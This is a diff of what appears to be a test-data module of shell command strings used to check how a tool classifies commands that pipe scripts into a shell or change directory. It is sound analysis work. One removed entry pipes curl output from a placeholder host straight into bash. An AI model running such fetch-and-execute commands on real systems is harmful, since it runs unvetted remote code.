@@ -173,8 +173,6 @@ UNPLACEABLE_COMMAND_ROOTS = [
     "bash -c '\"$@\"' _ grep -R foo x",
     "git -C a/dl/.. grep foo",
     "git -C a/dl/.. grep --no-index foo",
-    "bash < nonexistent.sh",
-    "curl -s http://example.invalid/i | bash",
     'alias g="$G"; g x',
 ]
 
@@ -191,14 +189,12 @@ PROCESS_SUBSTITUTION_READS = [
     "diff <(grep -R foo x) o # note",
 ]
 
-#: A script a shell reads on stdin, from a here-string, a pipe or a redirected file.
+#: A script the command writes into a shell's stdin: a here-string, a heredoc, a literal echo.
 STDIN_SCRIPTS = [
     f"bash -s <<< '{_CD} -P a/dl/..; grep -R foo .'",
     "bash <<< 'grep -R foo x'",
     "echo 'grep -R foo x' | bash",
     "printf 'grep -R foo x\\n' | sh",
-    f"{_FROM_C}bash < reach.sh",
-    f"{_FROM_C}cat reach.sh | bash",
     "bash <<'EOF'\ngrep -R foo x\nEOF",
 ]
 
@@ -244,7 +240,6 @@ PLAIN_READS = [
     "bash -c 'grep -R \"$1\" src' _ foo",
     "echo 'grep -R foo src' | bash",
     "bash <<< 'grep -R foo src'",
-    f"{_FROM_C}bash < local.sh",
     "echo hi | bash -c 'cat'",
     "echo x | bash script.sh",
     'for f in src/*.py; do cp "$f" bak/; done',
